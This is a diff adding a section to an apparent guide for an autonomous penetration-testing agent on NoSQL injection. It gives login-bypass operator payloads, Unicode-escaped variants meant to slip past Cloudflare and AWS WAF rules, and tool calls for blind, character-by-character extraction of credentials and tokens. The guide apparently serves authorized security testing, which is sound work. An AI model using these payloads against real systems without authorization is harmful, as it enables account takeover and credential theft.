@@ -237,6 +237,38 @@ DoS surface (use only with explicit authorization scope):
 - Prototype pollution: `__proto__` and `constructor.prototype` keys in JSON bodies polluting Object prototypes consumed downstream by query builders
 - `$regex` case-insensitive flag (`"$options": "i"`) widens matches that case-sensitive filters miss
 
+## Autonomous Metis Tool Orchestration for NoSQL Injection
+
+In enterprise environments, NoSQL injection is tested across format parsers, blind differential oracles, and WAF evasion strategies.
+
+### 1. Zonal Transmutation (JSON vs Bracket Notation)
+Many Node.js/Express applications use different body-parsing middleware for form-data vs JSON:
+- Test JSON injection: `{"password": {"$gt": ""}}`.
+- If blocked or rejected, transmute to form-urlencoded using `repeat_request(request_id, modifications={"transmute_zone": "form"})` with bracket notation: `password[$gt]=`.
+- Transmute back to JSON using `repeat_request(request_id, modifications={"transmute_zone": "json"})` if the form-based endpoint is unvulnerable but its underlying API parser accepts JSON.
+
+### 2. Autonomous WAF Evasion via Unicode Escapes
+When Cloudflare or AWS WAF blocks literal `$gt`, `$ne`, or `$regex` keys:
+- Invoke `generate_waf_evasion_variants`:
+  ```json
+  generate_waf_evasion_variants(
+    payload='{"username": {"$gt": ""}}',
+    vulnerability_type="nosql_injection"
+  )
+  ```
+- Replay JSON payloads with unicode-escaped dollar signs:
+  - `{"username": {"\u0024gt": ""}}`
+  - `{"password": {"\u0024regex": "^admin"}}`
+  The WAF string inspection rule checks for literal `$` or `$gt`, but JSON parsers (`JSON.parse()`) seamlessly unescape `\u0024` to `$` prior to passing the object into the ODM query builder.
+
+### 3. Deterministic Boolean Oracle for Blind Extraction
+When extracting tokens, hashes, or credentials character-by-character via `$regex`:
+- Avoid manual diffing. Use `evaluate_boolean_differential(truthy_id=known_match_req_id, falsy_id=mismatch_req_id, candidate_id=probe_req_id)`.
+- Use `normalize_dynamic_response` to strip volatile CSRF tokens and timestamps, ensuring stable boolean differential evaluation.
+
+### 4. Primitive Recording
+- Record successful NoSQL operator evaluation via `record_primitive(primitive_type="nosql_operator_injection", endpoint=path, details={"operator": "$gt"})` to chain with authentication bypass or data exfiltration.
+
 ## Testing Methodology
 
 1. **Identify query-receiving endpoints** — login, search, filter, lookup
